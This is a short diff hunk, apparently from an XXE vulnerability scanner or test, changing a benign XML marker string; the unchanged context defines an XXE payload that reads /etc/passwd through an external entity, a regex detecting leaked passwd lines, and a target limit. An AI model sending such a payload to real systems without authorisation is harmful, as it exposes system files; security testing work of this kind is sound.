@@ -16,7 +16,7 @@ PASSWD_SIG = re.compile(r"root:.*:0:0:")
 # Payload tiêm: khai báo thực thể ngoài đọc /etc/passwd.
 XXE_PAYLOAD = ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM '
                '"file:///etc/passwd">]><foo>&xxe;</foo>')
-BENIGN_XML = '<?xml version="1.0"?><foo>sentinel-benign</foo>'
+BENIGN_XML = '<?xml version="1.0"?><foo>truoli-benign</foo>'
 MAX_TARGETS = 5
 
 
